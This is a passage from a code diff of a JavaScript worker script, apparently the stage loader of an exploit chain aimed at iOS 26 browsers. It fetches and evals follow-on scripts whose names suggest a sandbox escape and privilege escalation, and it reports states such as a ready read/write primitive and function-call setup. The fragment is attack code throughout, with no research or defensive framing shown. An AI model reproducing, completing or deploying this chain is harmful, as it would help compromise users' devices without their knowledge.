+            const sbx1_script = getJS('sbx1_main_26.js');
+            if (sbx1_script) eval(sbx1_script);
+            const pe_script = getJS('../pe_main.js');
+            if (pe_script) eval(pe_script);
+          } catch (e) {
+            log('post_sbx_err|' + e);
+          }
+          fcall_close();
+          print('all_done');
+          self.postMessage({ type: 'redirect' });
+          } catch (eFc) {
+            print('fcall_setup_err|' + String(eFc).slice(0, 80));
+            try { postWorkerMessage({ type: 'worker_rw_ready', method: 'fcall_setup_err' }); } catch (ePm) {}
+          }
+          break;
+        }
+      case 'slow_fcall_done':
+        {
+          if (typeof slow_fcall_resolve === 'function') {
+            slow_fcall_resolve(p.slowFcallResult[0]);
+          }
+          break;
+        }
+    }
+  };
+  print('ios26_worker|v34|ready');
+})();
